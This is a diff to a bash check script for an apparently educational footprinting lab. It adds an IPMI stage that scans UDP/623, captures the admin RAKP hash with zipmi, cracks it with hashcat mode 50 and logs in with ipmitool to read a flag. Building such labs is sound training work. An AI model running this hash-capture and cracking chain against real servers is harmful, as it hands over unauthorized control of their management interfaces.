@@ -23,6 +23,7 @@ MYSQL_FLAG='TTP{footprinting_mysql_1e72d4}'
 MYSQL_PRIVATE_FLAG='TTP{footprinting_mysql_private_4d91a6}'
 MYSQL_PASS="$(printf 'pass%s' 'word')"
 RSH_FLAG='TTP{footprinting_rsh_6c91e4}'
+IPMI_FLAG='TTP{footprinting_ipmi_2f91c8}'
 
 ftp_scan="$(nmap -Pn -n -sV --version-light -p 21 "$HOST")"
 grep -Fq "vsftpd" <<<"$ftp_scan"
@@ -178,6 +179,53 @@ mount -v -t nfs -o vers=3,proto=tcp,nolock,port=2049,mountport=2049 "$nfs_host:/
 grep -Fq "Northstar NFS public export" "$tmp/nfs-public/readme.txt"
 grep -Fq "$NFS_FLAG" "$tmp/nfs-legacy/root-only.txt"
 echo "PASS NFS: mount exports and read root-owned data exposed by no_root_squash"
+
+ipmi_scan="$(nmap -Pn -n -sU -sV --version-light -p 623 --script ipmi-version "$HOST" 2>&1)"
+printf '%s\n' "$ipmi_scan"
+if ! grep -Eqi 'IPMI|Version: 2\.0' <<<"$ipmi_scan"; then
+  echo "IPMI UDP/623 version identification failed." >&2
+  exit 1
+fi
+echo "PASS IPMI: UDP/623 service and IPMI 2.0 identification"
+
+timeout 30s zipmi --json -H "$HOST" -U admin scan rakp >"$tmp/ipmi-rakp.json"
+python3 - "$tmp/ipmi-rakp.json" "$tmp/ipmi-rakp.hash" <<'PY'
+import json
+import sys
+with open(sys.argv[1], encoding="utf-8") as stream:
+    result = json.load(stream)
+matches = [
+    item for item in result.get("hashes", [])
+    if item.get("user") == "admin" and int(item.get("hc_mode", 0)) == 50
+]
+if not matches:
+    print("No admin RAKP HMAC-MD5 hash was returned.", file=sys.stderr)
+    print(json.dumps(result, indent=2), file=sys.stderr)
+    raise SystemExit(1)
+with open(sys.argv[2], "w", encoding="ascii") as stream:
+    stream.write(matches[0]["line"] + "\n")
+PY
+echo "PASS IPMI: RAKP2 HMAC-MD5 hash capture"
+
+hashcat -m 50 --hex-salt -a 0 "$tmp/ipmi-rakp.hash" /usr/local/share/footprinting-ipmi-wordlist.txt --potfile-path="$tmp/ipmi-hashcat.pot" --outfile="$tmp/ipmi-cracked.txt" --outfile-format=2 --quiet >"$tmp/ipmi-hashcat.log" 2>&1 || true
+if ! grep -Fxq 'trinity' "$tmp/ipmi-cracked.txt" 2>/dev/null; then
+  printf 'Hashcat did not recover the IPMI RAKP password. Output:\n%s\n' "$(cat "$tmp/ipmi-hashcat.log")" >&2
+  exit 1
+fi
+ipmi_password="$(head -n 1 "$tmp/ipmi-cracked.txt")"
+test "$ipmi_password" = "trinity"
+echo "PASS IPMI: Hashcat mode 50 offline password recovery"
+
+if ipmitool -N 1 -R 0 -I lanplus -C 3 -H "$HOST" -U admin -P deliberately-wrong mc info >"$tmp/ipmi-wrong-password.log" 2>&1; then
+  echo "IPMI cipher suite 3 unexpectedly accepted the wrong password." >&2
+  exit 1
+fi
+ipmi_info="$(ipmitool -N 2 -R 0 -I lanplus -C 3 -H "$HOST" -U admin -P "$ipmi_password" mc info)"
+grep -Fq 'IPMI Version : 2.0' <<<"$ipmi_info"
+ipmi_fru="$(ipmitool -N 2 -R 0 -I lanplus -C 3 -H "$HOST" -U admin -P "$ipmi_password" fru print 0)"
+grep -Fq "$IPMI_FLAG" <<<"$ipmi_fru"
+echo "PASS IPMI: authenticated cipher suite 3 and FRU asset tag retrieval"
+
 
 rsync_modules="$(rsync --list-only "rsync://${HOST}/")"
 grep -Fq "releases" <<<"$rsync_modules"
